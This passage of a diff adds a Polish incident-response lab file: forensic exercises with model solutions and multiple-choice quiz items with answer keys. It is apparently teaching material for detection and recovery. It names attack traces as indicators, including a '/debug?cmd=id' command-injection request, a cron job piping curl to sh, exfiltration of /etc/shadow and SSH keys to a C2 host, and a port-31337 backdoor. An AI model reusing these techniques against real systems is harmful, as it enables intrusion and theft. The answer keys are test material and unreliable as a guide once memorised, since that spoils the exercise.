+      "solution": "1) Hash paczki i manifest plików obliczone przy zbieraniu (lab), zapisane w chain_of_custody.txt z czasem i osobą. 2) Kopia paczki poza hostem (przechowywanie WORM / ograniczony dostęp); analiza zawsze na kopii roboczej. 3) Każde przekazanie (kto, kiedy, komu, po co) dopisane do łańcucha dowodowego. 4) Przed analizą i w raporcie: sha256sum -c manifest.sha256 — zgodność. 5) Narzędzia i ich wersje zapisane (lab: bash, procps, iproute2, coreutils). 6) Ustalenia w raporcie odwołują się do konkretnych plików dowodowych i ich hashy."
+    },
+    {
+      "prompt": "Wyciek: pcap 747 B do 127.0.0.77:8000, C2 przyjął 508 B (tar: application.properties, /etc/shadow, /root/.ssh). Oceń skutki i zaplanuj odtworzenie.",
+      "hint": "Każdy element paczki = sekret do rotacji.",
+      "solution": "application.properties → hasło bazy produkcyjnej: rotacja w bazie i aplikacji, przegląd logów bazy (logowania spoza aplikacji). /etc/shadow → hashe haseł kont: zmiana haseł kont ludzkich (łamanie offline), blokada kont nieużywanych. /root/.ssh → klucze prywatne (jeśli były) i authorized_keys: wymiana kluczy, sprawdzenie, gdzie klucze roota dawały dostęp (ruch boczny). Dodatkowo: ocena RODO (czy baza zawiera dane osobowe — dostęp do niej był możliwy hasłem z wycieku), zgłoszenie zgodnie z procedurą (KSC/NIS2 — rozdział GRC). Różnica pcap vs C2 (747 vs 508 B) to nagłówki HTTP i żądanie GET etapu 2."
+    },
+    {
+      "prompt": "Wskaż 5 warstw obrony z rozdziału 19, które przerwałyby ten atak, i miejsce w łańcuchu, w którym zadziałałaby każda.",
+      "hint": "19/01, 19/02, 19/04, 19/06, 19/07 + egress.",
+      "solution": "1) 19/01 konto systemowe zamiast roota — brak zapisu do /etc/cron.d i odczytu shadow (przerywa trwałość i część wycieku). 2) 19/07 MAC/Landlock — powłoka z JVM: error=13 (przerywa na RCE). 3) 19/04 Falco/Tetragon — alert/kill na proces potomny JVM (wykrycie w sekundę / blokada). 4) 19/06 FIM + 19/03 auditd — alert na nowy plik w /etc/cron.d i authorized_keys. 5) 19/02 centralne logi — zacieranie bezskuteczne, D1 na kolektorze. Plus egress filtering — C2 nieosiągalne (brak etapu 2 i wycieku) i przegląd kodu (brak /debug w produkcji — atak nie zaczyna się wcale)."
+    },
+    {
+      "prompt": "Opracuj plan pierwszych 60 minut reakcji po alercie D1 (zgodnie z kolejnością ulotności).",
+      "hint": "Potwierdzenie, triage, ograniczenie, komunikacja.",
+      "solution": "0–10 min: potwierdź alert w kolektorze (żądania 127.0.0.66, statusy 200, parametry cmd), powiadom lidera IR, otwórz zgłoszenie incydentu. 10–25 min: triage ulotny (ps z exe, ss, /proc podejrzanych PID, kopia /proc/PID/exe), potem pliki (cron, authorized_keys, /tmp, /dev/shm, /var/tmp), logi, FIM; manifest i hash paczki. 25–35 min: ograniczenie — blokada C2 i IP atakującego na zaporze, izolacja hosta lub zdjęcie z load balancera; zabicie tylnych drzwi po exe. 35–50 min: usunięcie trwałości, wydanie poprawionej wersji (bez /debug), rotacja hasła bazy. 50–60 min: ponowny triage = czysto, wstępny raport (oś czasu, IOC: 127.0.0.66, 127.0.0.77:8000, /var/tmp/.kw, cron php-sessionclean, klucz root@kali), plan sprawdzenia innych hostów."
+    },
+    {
+      "prompt": "Atak zaczął się od 6 żądań 404. Zaprojektuj detekcję rekonesansu aplikacji i oceń jej wartość.",
+      "hint": "Liczba 404 do znanych ścieżek w oknie, kontekst.",
+      "solution": "Reguła: z jednego IP ≥ 5 odpowiedzi 404 w 60 s na ścieżki ze słownika skanerów (/actuator/*, /.env, /admin, /swagger*, /wp-admin, /.git/config, /console) → alert średni; wzmocnienie: to samo IP później dostaje 200 na nietypowy endpoint → krytyczny (korelacja z D1). W labie: 6×404 w 1 s, potem /debug → 200. Wartość: wczesne ostrzeżenie (przed RCE), ale głośne w internecie (stałe skanowanie) — samodzielnie niska ważność, w korelacji bardzo wysoka. Obrona: WAF/rate limiting, Actuator tylko na porcie zarządzania i bez ekspozycji."
+    },
+    {
+      "prompt": "Przygotuj streszczenie incydentu dla kierownictwa (5 zdań, bez żargonu).",
+      "hint": "Co, skutek, przyczyna, działania, zapobieganie.",
+      "solution": "1) Napastnik wykorzystał zapomnianą funkcję diagnostyczną w aplikacji zamówień i przejął serwer, na którym działała z pełnymi uprawnieniami. 2) Wyniósł niewielki pakiet danych (508 B): hasło do bazy zamówień, zaszyfrowane hasła kont serwera i klucze dostępowe; zostawił sobie ukryte sposoby powrotu. 3) Wykryliśmy i odtworzyliśmy pełny przebieg dzięki centralnym logom i monitoringowi sieci, mimo że napastnik usunął ślady na serwerze. 4) Usunęliśmy wszystkie elementy pozostawione przez napastnika, zmieniliśmy hasła i klucze, wdrożyliśmy poprawioną wersję aplikacji; ponowna kontrola potwierdziła czysty stan. 5) Wdrażamy przegląd bezpieczeństwa kodu przed wydaniem, ograniczenie uprawnień aplikacji, blokadę nieautoryzowanych połączeń wychodzących i trzy nowe reguły wykrywania."
+    }
+  ],
+  "quiz": [
+    {
+      "question": "Sześć 404 z jednego IP w sekundę — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zacieranie śladów",
+        "B": "RCE przez endpoint diagnostyczny",
+        "C": "Rekonesans aplikacji",
+        "D": "Tylne drzwi maskujące się nazwą"
+      },
+      "correct": "C",
+      "explanation": "Lab: rekonesans.",
+      "code": "/actuator/health, /actuator/env, /.env, /admin, /api/v1/users, /swagger-ui.html z 127.0.0.66."
+    },
+    {
+      "question": "Sześć 404 z jednego IP w sekundę — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "exe, comm, cmdline, gniazda",
+        "B": "Porównanie z kolektorem, ctime logu",
+        "C": "Kolejne żądania, procesy potomne JVM",
+        "D": "Inne żądania z IP, czas, User-Agent"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: rekonesans.",
+      "code": "/actuator/health, /actuator/env, /.env, /admin, /api/v1/users, /swagger-ui.html z 127.0.0.66."
+    },
+    {
+      "question": "Sześć 404 z jednego IP w sekundę — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Zabicie po exe (po dowodach), reguła D2",
+        "B": "Alert na serie 404 do znanych ścieżek, WAF",
+        "C": "Wyłączenie endpointu, reguła D1",
+        "D": "Centralne logowanie, alert na rozbieżność"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: rekonesans.",
+      "code": "/actuator/health, /actuator/env, /.env, /admin, /api/v1/users, /swagger-ui.html z 127.0.0.66."
+    },
+    {
+      "question": "200 dla /debug?cmd=id — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "RCE przez endpoint diagnostyczny",
+        "B": "Rekonesans aplikacji",
+        "C": "Zacieranie śladów",
+        "D": "Tylne drzwi maskujące się nazwą"
+      },
+      "correct": "A",
+      "explanation": "Lab: wejście.",
+      "code": "Kolektor: 127.0.0.66 GET /debug?cmd=id → 200."
+    },
+    {
+      "question": "200 dla /debug?cmd=id — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Kolejne żądania, procesy potomne JVM",
+        "B": "Inne żądania z IP, czas, User-Agent",
+        "C": "exe, comm, cmdline, gniazda",
+        "D": "Porównanie z kolektorem, ctime logu"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: wejście.",
+      "code": "Kolektor: 127.0.0.66 GET /debug?cmd=id → 200."
+    },
+    {
+      "question": "200 dla /debug?cmd=id — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Centralne logowanie, alert na rozbieżność",
+        "B": "Zabicie po exe (po dowodach), reguła D2",
+        "C": "Wyłączenie endpointu, reguła D1",
+        "D": "Alert na serie 404 do znanych ścieżek, WAF"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: wejście.",
+      "code": "Kolektor: 127.0.0.66 GET /debug?cmd=id → 200."
+    },
+    {
+      "question": "Lokalny access.log bez wpisów atakującego — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Rekonesans aplikacji",
+        "B": "Zacieranie śladów",
+        "C": "RCE przez endpoint diagnostyczny",
+        "D": "Tylne drzwi maskujące się nazwą"
+      },
+      "correct": "B",
+      "explanation": "Lab: zacieranie.",
+      "code": "Kolektor 65, lokalnie 57 — brak 8."
+    },
+    {
+      "question": "Lokalny access.log bez wpisów atakującego — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Kolejne żądania, procesy potomne JVM",
+        "B": "Inne żądania z IP, czas, User-Agent",
+        "C": "exe, comm, cmdline, gniazda",
+        "D": "Porównanie z kolektorem, ctime logu"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: zacieranie.",
+      "code": "Kolektor 65, lokalnie 57 — brak 8."
+    },
+    {
+      "question": "Lokalny access.log bez wpisów atakującego — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Wyłączenie endpointu, reguła D1",
+        "B": "Alert na serie 404 do znanych ścieżek, WAF",
+        "C": "Centralne logowanie, alert na rozbieżność",
+        "D": "Zabicie po exe (po dowodach), reguła D2"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: zacieranie.",
+      "code": "Kolektor 65, lokalnie 57 — brak 8."
+    },
+    {
+      "question": "Proces [kworker/u8:2-events] z plikiem w /var/tmp — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zacieranie śladów",
+        "B": "Tylne drzwi maskujące się nazwą",
+        "C": "RCE przez endpoint diagnostyczny",
+        "D": "Rekonesans aplikacji"
+      },
+      "correct": "B",
+      "explanation": "Lab: maskowanie.",
+      "code": "/proc/4448/exe → /var/tmp/.kw."
+    },
+    {
+      "question": "Proces [kworker/u8:2-events] z plikiem w /var/tmp — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Porównanie z kolektorem, ctime logu",
+        "B": "Kolejne żądania, procesy potomne JVM",
+        "C": "Inne żądania z IP, czas, User-Agent",
+        "D": "exe, comm, cmdline, gniazda"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: maskowanie.",
+      "code": "/proc/4448/exe → /var/tmp/.kw."
+    },
+    {
+      "question": "Proces [kworker/u8:2-events] z plikiem w /var/tmp — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Zabicie po exe (po dowodach), reguła D2",
+        "B": "Wyłączenie endpointu, reguła D1",
+        "C": "Alert na serie 404 do znanych ścieżek, WAF",
+        "D": "Centralne logowanie, alert na rozbieżność"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: maskowanie.",
+      "code": "/proc/4448/exe → /var/tmp/.kw."
+    },
+    {
+      "question": "Nasłuch na 31337 — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Tylne drzwi sieciowe",
+        "B": "Rekonesans aplikacji",
+        "C": "Zacieranie śladów",
+        "D": "RCE przez endpoint diagnostyczny"
+      },
+      "correct": "A",
+      "explanation": "Lab: port.",
+      "code": "ss -tlnp: \".kw\" na 0.0.0.0:31337."
+    },
+    {
+      "question": "Nasłuch na 31337 — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Porównanie z kolektorem, ctime logu",
+        "B": "Inne żądania z IP, czas, User-Agent",
+        "C": "Połączenia przychodzące, zapora",
+        "D": "Kolejne żądania, procesy potomne JVM"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: port.",
+      "code": "ss -tlnp: \".kw\" na 0.0.0.0:31337."
+    },
+    {
+      "question": "Nasłuch na 31337 — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Wyłączenie endpointu, reguła D1",
+        "B": "Alert na serie 404 do znanych ścieżek, WAF",
+        "C": "Centralne logowanie, alert na rozbieżność",
+        "D": "Zamknięcie, filtrowanie ruchu przychodzącego"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: port.",
+      "code": "ss -tlnp: \".kw\" na 0.0.0.0:31337."
+    },
+    {
+      "question": "Cron php-sessionclean z curl | sh — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "RCE przez endpoint diagnostyczny",
+        "B": "Trwałość przez cron z timestompingiem",
+        "C": "Rekonesans aplikacji",
+        "D": "Zacieranie śladów"
+      },
+      "correct": "B",
+      "explanation": "Lab: trwałość.",
+      "code": "Plik spoza bazy FIM, mtime 2025, ctime dziś."
+    },
+    {
+      "question": "Cron php-sessionclean z curl | sh — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Kolejne żądania, procesy potomne JVM",
+        "B": "Inne żądania z IP, czas, User-Agent",
+        "C": "Treść, ctime, FIM",
+        "D": "Porównanie z kolektorem, ctime logu"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: trwałość.",
+      "code": "Plik spoza bazy FIM, mtime 2025, ctime dziś."
+    },
+    {
+      "question": "Cron php-sessionclean z curl | sh — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie, reguła D3",
+        "B": "Wyłączenie endpointu, reguła D1",
+        "C": "Centralne logowanie, alert na rozbieżność",
+        "D": "Alert na serie 404 do znanych ścieżek, WAF"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: trwałość.",
+      "code": "Plik spoza bazy FIM, mtime 2025, ctime dziś."
+    },
+    {
+      "question": "Nowy klucz root@kali — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "RCE przez endpoint diagnostyczny",
+        "B": "Rekonesans aplikacji",
+        "C": "Zacieranie śladów",
+        "D": "Trwałość przez klucz SSH"
+      },
+      "correct": "D",
+      "explanation": "Lab: klucz.",
+      "code": "authorized_keys roota dodany w trakcie ataku."
+    },
+    {
+      "question": "Nowy klucz root@kali — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Kolejne żądania, procesy potomne JVM",
+        "B": "Logowania tym kluczem na innych hostach",
+        "C": "Inne żądania z IP, czas, User-Agent",
+        "D": "Porównanie z kolektorem, ctime logu"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: klucz.",
+      "code": "authorized_keys roota dodany w trakcie ataku."
+    },
+    {
+      "question": "Nowy klucz root@kali — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Alert na serie 404 do znanych ścieżek, WAF",
+        "B": "Wyłączenie endpointu, reguła D1",
+        "C": "Centralne logowanie, alert na rozbieżność",
+        "D": "Usunięcie, PermitRootLogin no"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: klucz.",
+      "code": "authorized_keys roota dodany w trakcie ataku."
+    },
+    {
+      "question": "POST do 127.0.0.77:8000/upload — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Rekonesans aplikacji",
+        "B": "Zacieranie śladów",
+        "C": "Wyciek danych",
+        "D": "RCE przez endpoint diagnostyczny"
+      },
+      "correct": "C",
+      "explanation": "Lab: wyciek.",
+      "code": "pcap: 747 B do C2."
+    },
+    {
+      "question": "POST do 127.0.0.77:8000/upload — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Inne żądania z IP, czas, User-Agent",
+        "B": "Zawartość (tar), czas, rozmiar",
+        "C": "Porównanie z kolektorem, ctime logu",
+        "D": "Kolejne żądania, procesy potomne JVM"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: wyciek.",
+      "code": "pcap: 747 B do C2."
+    },
+    {
+      "question": "POST do 127.0.0.77:8000/upload — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Rotacja wszystkich sekretów z paczki",
+        "B": "Centralne logowanie, alert na rozbieżność",
+        "C": "Alert na serie 404 do znanych ścieżek, WAF",
+        "D": "Wyłączenie endpointu, reguła D1"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: wyciek.",
+      "code": "pcap: 747 B do C2."
+    },
+    {
+      "question": "Ostatnie żądanie ataku zostało w lokalnym logu — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Rekonesans aplikacji",
+        "B": "Żądanie zapisane po czyszczeniu (logowanie po zakończeniu obsługi)",
+        "C": "RCE przez endpoint diagnostyczny",
+        "D": "Zacieranie śladów"
+      },
+      "correct": "B",
+      "explanation": "Lab: kolejność.",
+      "code": "Brakuje 8 z 9 wpisów."
+    },
+    {
+      "question": "Ostatnie żądanie ataku zostało w lokalnym logu — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Porównanie z kolektorem, ctime logu",
+        "B": "Kolejne żądania, procesy potomne JVM",
+        "C": "Kolejność zapisu w aplikacji",
+        "D": "Inne żądania z IP, czas, User-Agent"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: kolejność.",
+      "code": "Brakuje 8 z 9 wpisów."
+    },
+    {
+      "question": "Ostatnie żądanie ataku zostało w lokalnym logu — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Ślad niekompletnego zacierania — ważny dowód",
+        "B": "Alert na serie 404 do znanych ścieżek, WAF",
+        "C": "Wyłączenie endpointu, reguła D1",
+        "D": "Centralne logowanie, alert na rozbieżność"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: kolejność.",
+      "code": "Brakuje 8 z 9 wpisów."
+    },
+    {
+      "question": "Tylne drzwi nie startują z /dev/shm — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zacieranie śladów",
+        "B": "Rekonesans aplikacji",
+        "C": "RCE przez endpoint diagnostyczny",
+        "D": "/dev/shm zamontowany z noexec"
+      },
+      "correct": "D",
+      "explanation": "Lab: noexec.",
+      "code": "Pierwsza wersja ataku: brak procesu."
+    },
+    {
+      "question": "Tylne drzwi nie startują z /dev/shm — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "mount | grep shm",
+        "B": "Porównanie z kolektorem, ctime logu",
+        "C": "Kolejne żądania, procesy potomne JVM",
+        "D": "Inne żądania z IP, czas, User-Agent"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: noexec.",
+      "code": "Pierwsza wersja ataku: brak procesu."
+    },
+    {
+      "question": "Tylne drzwi nie startują z /dev/shm — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Wyłączenie endpointu, reguła D1",
+        "B": "noexec także na /tmp, /var/tmp — ale skrypty przez interpreter dalej działają",
+        "C": "Alert na serie 404 do znanych ścieżek, WAF",
+        "D": "Centralne logowanie, alert na rozbieżność"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: noexec.",
+      "code": "Pierwsza wersja ataku: brak procesu."
+    },
+    {
+      "question": "Analityk zabił proces przed triage — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Rekonesans aplikacji",
+        "B": "RCE przez endpoint diagnostyczny",
+        "C": "Zacieranie śladów",
+        "D": "Złamana kolejność ulotności"
+      },
+      "correct": "D",
+      "explanation": "Pułapki.",
+      "code": "Brak /proc/PID — nie wiadomo, co to było."
+    },
+    {
+      "question": "Analityk zabił proces przed triage — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Kolejne żądania, procesy potomne JVM",
+        "B": "Porównanie z kolektorem, ctime logu",
+        "C": "Co zostało (pliki, logi)",
+        "D": "Inne żądania z IP, czas, User-Agent"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Pułapki.",
+      "code": "Brak /proc/PID — nie wiadomo, co to było."
+    },
+    {
+      "question": "Analityk zabił proces przed triage — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Wyłączenie endpointu, reguła D1",
+        "B": "Procedura: dowody przed ograniczeniem",
+        "C": "Alert na serie 404 do znanych ścieżek, WAF",
+        "D": "Centralne logowanie, alert na rozbieżność"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Pułapki.",
+      "code": "Brak /proc/PID — nie wiadomo, co to było."
+    },
+    {
+      "question": "Reguła D1 trafia legalny ruch — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zbyt szeroki wzorzec",
+        "B": "Zacieranie śladów",
+        "C": "RCE przez endpoint diagnostyczny",
+        "D": "Rekonesans aplikacji"
+      },
+      "correct": "A",
+      "explanation": "Detekcje.",
+      "code": "Alert dla /api/orders?sort=a;b."
+    },
+    {
+      "question": "Reguła D1 trafia legalny ruch — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Porównanie z kolektorem, ctime logu",
+        "B": "Kolejne żądania, procesy potomne JVM",
+        "C": "Inne żądania z IP, czas, User-Agent",
+        "D": "Test ujemny na ruchu legalnym"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Detekcje.",
+      "code": "Alert dla /api/orders?sort=a;b."
+    },
+    {
+      "question": "Reguła D1 trafia legalny ruch — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Centralne logowanie, alert na rozbieżność",
+        "B": "Alert na serie 404 do znanych ścieżek, WAF",
+        "C": "Zawężenie (status, endpoint, kontekst)",
+        "D": "Wyłączenie endpointu, reguła D1"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Detekcje.",
+      "code": "Alert dla /api/orders?sort=a;b."
+    },
+    {
+      "question": "Po oczyszczeniu D1 nadal liczy trafienia — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "RCE przez endpoint diagnostyczny",
+        "B": "Zacieranie śladów",
+        "C": "Rekonesans aplikacji",
+        "D": "Dane historyczne, nie nowy atak"
+      },
+      "correct": "D",
+      "explanation": "Lab: po.",
+      "code": "Kolektor zawiera historyczne wpisy ataku."
+    },
+    {
+      "question": "Po oczyszczeniu D1 nadal liczy trafienia — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Czas trafień",
+        "B": "Kolejne żądania, procesy potomne JVM",
+        "C": "Porównanie z kolektorem, ctime logu",
+        "D": "Inne żądania z IP, czas, User-Agent"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: po.",
+      "code": "Kolektor zawiera historyczne wpisy ataku."
+    },
+    {
+      "question": "Po oczyszczeniu D1 nadal liczy trafienia — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Centralne logowanie, alert na rozbieżność",
+        "B": "Alert na serie 404 do znanych ścieżek, WAF",
+        "C": "Okno czasowe reguły, oznaczenie incydentu",
+        "D": "Wyłączenie endpointu, reguła D1"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: po.",
+      "code": "Kolektor zawiera historyczne wpisy ataku."
+    },
+    {
+      "question": "Hasło bazy z wycieku nadal działa — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "RCE przez endpoint diagnostyczny",
+        "B": "Niepełne odtworzenie",
+        "C": "Zacieranie śladów",
+        "D": "Rekonesans aplikacji"
+      },
+      "correct": "B",
+      "explanation": "Odtworzenie.",
+      "code": "Po sprzątaniu brak rotacji."
+    },
+    {
+      "question": "Hasło bazy z wycieku nadal działa — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Lista sekretów w paczce",
+        "B": "Porównanie z kolektorem, ctime logu",
+        "C": "Inne żądania z IP, czas, User-Agent",
+        "D": "Kolejne żądania, procesy potomne JVM"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Odtworzenie.",
+      "code": "Po sprzątaniu brak rotacji."
+    },
+    {
+      "question": "Hasło bazy z wycieku nadal działa — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Centralne logowanie, alert na rozbieżność",
+        "B": "Rotacja hasła bazy, kluczy, haseł kont",
+        "C": "Wyłączenie endpointu, reguła D1",
+        "D": "Alert na serie 404 do znanych ścieżek, WAF"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Odtworzenie.",
+      "code": "Po sprzątaniu brak rotacji."
+    },
+    {
+      "question": "Aplikacja po restarcie ma nadal /debug — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zacieranie śladów",
+        "B": "Rekonesans aplikacji",
+        "C": "Nienaprawiona przyczyna",
+        "D": "RCE przez endpoint diagnostyczny"
+      },
+      "correct": "C",
+      "explanation": "Lab: fixed.",
+      "code": "Restart tą samą wersją."
+    },
+    {
+      "question": "Aplikacja po restarcie ma nadal /debug — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Porównanie z kolektorem, ctime logu",
+        "B": "Kolejne żądania, procesy potomne JVM",
+        "C": "Inne żądania z IP, czas, User-Agent",
+        "D": "Wersja, konfiguracja"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: fixed.",
+      "code": "Restart tą samą wersją."
+    },
+    {
+      "question": "Aplikacja po restarcie ma nadal /debug — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Wyłączenie endpointu, reguła D1",
+        "B": "Centralne logowanie, alert na rozbieżność",
+        "C": "Alert na serie 404 do znanych ścieżek, WAF",
+        "D": "Wydanie bez /debug, test bezpieczeństwa"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: fixed.",
+      "code": "Restart tą samą wersją."
+    },
+    {
+      "question": "Aplikacja działała jako root — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "RCE przez endpoint diagnostyczny",
+        "B": "Błąd konfiguracji (19/01)",
+        "C": "Rekonesans aplikacji",
+        "D": "Zacieranie śladów"
+      },
+      "correct": "B",
+      "explanation": "Przyczyna.",
+      "code": "Atakujący pisał do /etc/cron.d i czytał shadow."
+    },
+    {
+      "question": "Aplikacja działała jako root — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Kolejne żądania, procesy potomne JVM",
+        "B": "Porównanie z kolektorem, ctime logu",
+        "C": "Użytkownik procesu",
+        "D": "Inne żądania z IP, czas, User-Agent"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Przyczyna.",
+      "code": "Atakujący pisał do /etc/cron.d i czytał shadow."
+    },
+    {
+      "question": "Aplikacja działała jako root — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Konto systemowe, AmbientCapabilities",
+        "B": "Alert na serie 404 do znanych ścieżek, WAF",
+        "C": "Wyłączenie endpointu, reguła D1",
+        "D": "Centralne logowanie, alert na rozbieżność"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Przyczyna.",
+      "code": "Atakujący pisał do /etc/cron.d i czytał shadow."
+    },
+    {
+      "question": "Brak alertu z Falco na spawn z JVM — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "RCE przez endpoint diagnostyczny",
+        "B": "Zacieranie śladów",
+        "C": "Brak warstwy runtime (19/04)",
+        "D": "Rekonesans aplikacji"
+      },
+      "correct": "C",
+      "explanation": "Luka.",
+      "code": "Na hoście nie było sensora."
+    },
+    {
+      "question": "Brak alertu z Falco na spawn z JVM — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Inne żądania z IP, czas, User-Agent",
+        "B": "Pokrycie sensorami",
+        "C": "Porównanie z kolektorem, ctime logu",
+        "D": "Kolejne żądania, procesy potomne JVM"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Luka.",
+      "code": "Na hoście nie było sensora."
+    },
+    {
+      "question": "Brak alertu z Falco na spawn z JVM — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Wdrożenie reguły „JVM spawned process”",
+        "B": "Alert na serie 404 do znanych ścieżek, WAF",
+        "C": "Centralne logowanie, alert na rozbieżność",
+        "D": "Wyłączenie endpointu, reguła D1"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Luka.",
+      "code": "Na hoście nie było sensora."
+    },
+    {
+      "question": "Brak egress filtering — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "RCE przez endpoint diagnostyczny",
+        "B": "Rekonesans aplikacji",
+        "C": "Zacieranie śladów",
+        "D": "Brak ograniczenia ruchu wychodzącego"
+      },
+      "correct": "D",
+      "explanation": "Luka.",
+      "code": "Serwer swobodnie łączył się z C2."
+    },
+    {
+      "question": "Brak egress filtering — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Kolejne żądania, procesy potomne JVM",
+        "B": "Porównanie z kolektorem, ctime logu",
+        "C": "Reguły zapory",
+        "D": "Inne żądania z IP, czas, User-Agent"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Luka.",
+      "code": "Serwer swobodnie łączył się z C2."
+    },
+    {
+      "question": "Brak egress filtering — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Centralne logowanie, alert na rozbieżność",
+        "B": "Alert na serie 404 do znanych ścieżek, WAF",
